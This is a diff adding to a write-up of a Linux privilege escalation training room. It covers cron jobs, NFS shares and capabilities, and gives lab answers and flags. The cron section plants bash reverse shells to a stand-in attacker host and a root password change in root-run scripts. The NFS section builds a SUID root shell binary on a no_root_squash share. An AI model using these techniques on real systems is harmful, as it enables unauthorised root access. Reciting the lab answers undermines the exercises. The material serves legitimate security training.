@@ -468,3 +468,316 @@ uid=0(root) gid=1000(john) groups=1000(john),4(adm),4(cdrom),27(sudo),30(dip),46
 ```
 
 Next, you will have to exploit a similar vulnerability on the target system.
+
+### Questions
+
+How many binaries have set capabilities?
+
+> 6
+
+What is the full path of the binary that can be used to gain root through its capabilities?
+
+> /usr/bin/python3.12
+
+What are the contents of `/root/flag.txt`?
+
+> THM{caps_getting_r00T}
+
+## Task 6. Privilege Escalation: Cron Jobs
+
+<img src="images/Linux_Privilege_Escalation_Basics_8.png" title="" alt="" width="846"/>
+
+<img src="images/Linux_Privilege_Escalation_Basics_9.png" title="" alt="" width="786"/>
+
+> **Note:** Terminate the previous VM before starting the new VM in this task. You may also need to start the AttackBox to complete this challenge.
+
+Cron jobs are used to run scripts or binaries at specific times. By default, they run with the privileges of their owners and not the current user. While properly configured cron jobs are not inherently vulnerable, they can provide a privilege escalation vector under some conditions.  
+If there is a scheduled task that runs with root privileges and you can change the script that will be run, then your script will run with root privileges.
+
+Cron job configurations are stored as crontabs (cron tables) to see the next time and date the task will run.
+
+Each user on the system has their crontab file and can run specific tasks whether they are logged in or not. As you can expect, the goal will be to find a cron job set by root and have it run our script, ideally a shell.
+
+Any user can read the file keeping system-wide cron jobs under `/etc/crontab`.
+
+While CTF machines can have cron jobs running every minute or every 5 minutes, you will more often see tasks that run daily, weekly, or monthly in penetration test engagements.
+
+> **Info:** The entries on the target machine will be different than the ones used in these examples.
+
+```shell-session
+john@cron-box:~$ cat /etc/crontab
+# /etc/crontab: system-wide crontab
+# Unlike any other crontab you don't have to run the `crontab'
+# command to install the new version when you edit this file
+# and files in /etc/cron.d. These files also have username fields,
+# that none of the other crontabs do.
+
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+
+# Example of job definition:
+# .---------------- minute (0 - 59)
+# |  .------------- hour (0 - 23)
+# |  |  .---------- day of month (1 - 31)
+# |  |  |  .------- month (1 - 12) OR jan,feb,mar,apr ...
+# |  |  |  |  .---- day of week (0 - 6) (Sunday=0 or 7) OR sun,mon,tue,wed,thu,fri,sat
+# |  |  |  |  |
+# *  *  *  *  * user-name command to be executed
+17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly
+25 6    * * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )
+47 6    * * 7   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.weekly )
+52 6    1 * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.monthly )
+#
+* * * * * root /home/john/Desktop/backup.sh
+```
+
+You can see the `backup.sh` script was configured to run every minute. The content of the file shows a simple script that creates a backup of the `prices.xls` file.
+
+```shell-session
+john@cron-box:~$ ls -la backup.sh
+-rwxrwxrwx 1 root root 142 Apr 28 14:23 backup.sh
+```
+
+As the current user can access this script, you can modify it to create a reverse shell with root privileges.
+
+The script will use the tools available on the target system to launch a reverse shell.
+Two points to note:
+
+1. The command syntax will vary depending on the available tools. (e.g., `nc` will probably not support the `-e` option you may have seen used in other cases)
+2. You should always prefer to start reverse shells, as you don't want to compromise the system integrity during a real penetration testing engagement.
+
+The file should look like this:
+
+```shell-session
+john@cron-box:~$ cat backup.sh
+#!/bin/bash
+bash -i >& /dev/tcp/CONNECTION_IP/6666 0>&1
+```
+
+You then run a listener on your attacking machine to receive the incoming connection.
+
+```shell-session
+root@CONNECTION_IP:~# nc -nlvp 6666
+listening on [any] 6666 ...
+connect to [CONNECTION_IP] from (UNKNOWN) [10.48.170.24] 43550
+bash: cannot set terminal process group (4483): Inappropriate ioctl for device
+bash: no job control in this shell
+root@targetsystem:~# id
+id
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+Crontab is always worth checking, as it can sometimes lead to easy privilege escalation vectors. The following scenario is not uncommon in companies that do not have a certain cyber security maturity level.
+
+System administrators need to run a script at regular intervals. They create a cron job to do this. After a while, the script becomes useless, and they delete it but forget to clean the relevant cron job.
+
+```shell-session
+john@cron-box:~$ cat /etc/crontab
+# /etc/crontab: system-wide crontab
+# Unlike any other crontab you don't have to run the `crontab'
+# command to install the new version when you edit this file
+# and files in /etc/cron.d. These files also have username fields,
+# that none of the other crontabs do.
+
+SHELL=/bin/sh
+PATH=/home/user:/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+
+# Example of job definition:
+# .---------------- minute (0 - 59)
+# |  .------------- hour (0 - 23)
+# |  |  .---------- day of month (1 - 31)
+# |  |  |  .------- month (1 - 12) OR jan,feb,mar,apr ...
+# |  |  |  |  .---- day of week (0 - 6) (Sunday=0 or 7) OR sun,mon,tue,wed,thu,fri,sat
+# |  |  |  |  |
+# *  *  *  *  * user-name command to be executed
+17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly
+25 6    * * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )
+47 6    * * 7   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.weekly )
+52 6    1 * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.monthly )
+#
+* * * * * root antivirus.sh
+john@cron-box:~$ locate antivirus.sh
+john@cron-box:~$
+```
+
+The example above shows a similar situation where the `antivirus.sh` script was deleted, but the cron job still exists. If the full path of the script is not defined (as it was done for the `backup.sh` script), cron will refer to the paths listed under the `PATH` variable in the `/etc/crontab` file. In this case, you should be able to create a script named `antivirus.sh` under a writable directory listed in the `PATH` variable, and it should be run by the cron job. The file on the target system should look similar to the previous one.
+
+```shell-session
+john@cron-box:~$ cat antivirus.sh
+#!/bin/bash
+bash -i >& /dev/tcp/CONNECTION_IP/7777 0>&1
+```
+
+The incoming reverse shell connection has root privileges:
+
+```shell-session
+root@CONNECTION_IP:~# nc -nlvp 7777
+listening on [any] 6666 ...
+connect to [CONNECTION_IP] from (UNKNOWN) [10.48.170.24] 59838
+bash: cannot set terminal process group (7275): Inappropriate ioctl for device
+bash: no job control in this shell
+id
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+Another way of exploiting this is simply changing the root password by adding the following line to the vulnerable script.
+
+`echo "root:newpass" | chpasswd`
+
+Then you can simply log in as root after the job is run by calling `su` and supplying your new password.
+
+If you ever find an existing script or task attached to a cron job, it is always worth spending time to understand the function of the script and how any tool is used within the context. For example, `tar`, `7z`, `rsync`, etc., can be exploited using their wildcard feature.
+
+While a lot of the time you will find cron jobs in `/etc/crontab`, this is not the only place where they can be defined. The other locations are:
+
+- `/etc/cron.d/`— a directory for drop-in crontab fragments, typically used by packages. Same format as `/etc/crontab` (includes the user field).
+- `/etc/cron.hourly/` — scripts here are run once per hour.
+- `/etc/cron.daily/` — scripts here are run once per day.
+- `/etc/cron.weekly/` — scripts here are run once per week.
+- `/etc/cron.monthly/` — scripts here are run once per month.
+- `/var/spool/cron/crontabs/` (Debian/Ubuntu) — each user's personal crontab lives here as a file named after the user.
+
+Next, you will have to exploit a similar vulnerability on the target system.
+
+### Questions
+
+What is the full path of the cron job that can be exploited?
+
+> /etc/cron.d/cleanup
+
+What are the contents of /root/flag.txt?
+
+> THM{g0t-r00t-from-cr0n}
+
+## Task 7. Privilege Escalation: NFS
+
+<img src="images/Linux_Privilege_Escalation_Basics_8.png" title="" alt="" width="846"/>
+
+<img src="images/Linux_Privilege_Escalation_Basics_9.png" title="" alt="" width="786"/>
+
+> **Note:** Terminate the previous VM before starting the new VM in this task. You may also need to start the AttackBox to complete this challenge.
+
+Privilege escalation vectors are not confined to internal access. Shared folders and remote management interfaces such as SSH and Telnet can also help you gain root access on the target system. Some cases will also require using both vectors, e.g., finding a root SSH private key on the target system and connecting via SSH with root privileges instead of trying to increase your current user’s privilege level.
+
+Another vector is a misconfigured network shell. This vector can sometimes be seen during penetration testing engagements when a network backup system is present.
+
+NFS (Network File Sharing) configuration is kept in the `/etc/exports` file. This file is created during the NFS server installation and can usually be read by users.
+
+> **Info:** The shares in this task examples and the ones you will target may be different.
+
+```shell-session
+john@nfs-box:~$ cat /etc/exports
+# /etc/exports: the access control list for filesystems which may be exported
+#               to NFS clients.  See exports(5).
+#
+# Example for NFSv2 and NFSv3:
+# /srv/homes       hostname1(rw,sync,no_subtree_check) hostname2(ro,sync,no_subtree_check)
+#
+# Example for NFSv4:
+# /srv/nfs4        gss/krb5i(rw,sync,fsid=0,crossmnt,no_subtree_check)
+# /srv/nfs4/homes  gss/krb5i(rw,sync,no_subtree_check)
+
+/tmp *(rw,sync,insecure,no_root_squash,no_subtree_check)
+/mnt/sharedfolder *(rw,sync,insecure,no_subtree_check)
+/backups *(rw,sync,insecure,no_root_squash,no_subtree_check)
+```
+
+The critical element for this privilege escalation vector is the **no_root_squash** option you can see above. By default, NFS will change the root user to `nfsnobody`, stripping any file from operating with root privileges. If the **no_root_squash** option is present on a writable share, we can create an executable(that would be owned by root) with the SUID bit set and run it on the target system.
+
+To start, enumerate the target shares from your attacking machine.
+
+```shell-session
+root@CONNECTION_IP:~# showmount -e 10.49.177.23
+Export list for 10.49.177.23:
+/backups          *
+/mnt/sharedfolder *
+/tmp              *
+```
+
+You can then mount one of the **no_root_squash** shares to your attacking machine and start building your executable.
+
+```shell-session
+root@CONNECTION_IP:~# mkdir /tmp/backupsonattackermachine
+root@CONNECTION_IP:~# mount -o rw 10.49.177.23:/backups /tmp/backupsonattackermachine
+root@CONNECTION_IP:~# cd /tmp/backupsonattackermachine
+```
+
+As you can set SUID bits, a simple executable that will run `/bin/bash` on the target system will do the job.
+
+```shell-session
+int main() {
+setgid(0);
+setuid(0);
+system("/bin/bash");
+return 0;
+}
+```
+
+Once you compile the code, you can set the SUID bit.
+
+> **Info:** You should also make sure that the file is owned by root (i.e. `root:root`).
+
+```shell-session
+root@CONNECTION_IP:/tmp/backupsonattackermachine# gcc nfs.c -o nfs -w -static
+root@CONNECTION_IP:/tmp/backupsonattackermachine# chmod +s nfs
+root@CONNECTION_IP:/tmp/backupsonattackermachine# ls -l nfs
+-rwsr-sr-x 1 root root 16712 Jun 17 16:24 nfs
+```
+
+You will see below that both files (`nfs.c` and `nfs`) are present on the target system. If you are on the mounted share, there is no need to transfer them.
+
+Then, you can switch back to the target and run your uploaded binary.
+
+```shell-session
+john@nfs-box:~$ id
+john@nfs-box:~$ whoami
+john
+john@nfs-box:/backups$ ls -l
+total 24
+-rwsr-sr-x 1 root root 16712 Jun 17 16:24 nfs
+-rw-r--r-- 1 root root    76 Jun 17 16:24 nfs.c
+john@nfs-box:~$ ./nfs
+root@nfs-box:~# id
+uid=0(root) gid=0(root) groups=0(root),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),120(lpadmin),131(lxd),132(sambashare),1000(alper)
+root@nfs-box:~# whoami
+root
+```
+
+Notice the nfs executable has the SUID bit set on the target system and runs with root privileges.
+
+Next, you will have to exploit a similar vulnerability on the target system.
+
+### Questions
+
+What is the full path of the mountable share?
+
+> /opt/nfs
+
+What are the contents of /root/flag.txt?
+
+> THM{exports-r00T-nfs}
+
+## Task 8. Conclusion
+
+In this room, you worked through the most common misconfigurations that turn an ordinary Linux user into root.
+
+- You abused overly permissive sudo rules to run privileged commands as another user.
+- You hunted down SUID binaries that execute as their owner and turned them into shells.
+- You hijacked the PATH environment variable to trick privileged scripts into running attacker-controlled binaries.
+- You exploited Linux capabilities left on the wrong executables.
+- You abused writable cron jobs running as root.
+- You exploited a misconfigured NFS share with no_root_squash to plant a root-owned SUID binary from your own machine.
+
+The common thread across all of these is the same: privilege escalation rarely comes from a single dramatic flaw; it comes from a small misconfiguration that hands you something you weren't supposed to have. Enumerate carefully, check the permissions on everything that runs as another user, and the path up almost always reveals itself.
+
+Next, in the [Linux Privilege Escalation: Automation](https://tryhackme.com/room/linprivautomation) room, we will take a look at automating the enumeration process and running public exploits.
+
+### Questions
+
+Done with the basics!
+
+> No answer needed
+
+---
+
+5:50 PM, 21/12/2026 * Thv0n9K1nG
